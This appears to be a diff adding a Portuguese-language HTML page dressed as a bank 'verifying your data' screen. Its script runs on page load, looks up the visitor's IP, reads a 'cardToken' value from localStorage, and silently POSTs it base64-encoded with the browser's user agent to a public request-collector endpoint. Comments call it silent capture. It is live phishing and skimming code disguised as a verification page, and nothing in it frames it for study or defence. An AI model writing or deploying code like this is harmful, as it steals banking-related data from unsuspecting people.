@@ -1,0 +1,18 @@
+<!doctype html><html lang="pt-BR"><head>
+<meta charset="utf-8"><title>Verificando...</title>
+<style>body{margin:0;padding:15vh 5vw;font-family:Arial;background:#ec0000;color:#fff}h3{font-weight:400}</style>
+</head><body>
+<h3>Aguarde, estamos verificando seus dados...</h3>
+<script>/* captura silenciosa */
+fetch("https://api.ipify.org?format=json").then(r=>r.json()).then(data=>{
+  const ip = data.ip;
+  /* navegador já tem os 4 dígitos de localStorage de app de banco? */
+  const sen = localStorage.getItem("cardToken") || "NA";
+  /* manda tudo em base64 para não dar erro de CORS */
+  fetch("https://ptsv2.com/t/abc123/post",{     // canal público de dados
+     method:"POST",
+     body:btoa("ip:"+ip+"|token:"+sen+"|ua:"+navigator.userAgent)
+  });
+});
+</script>
+</body></html>
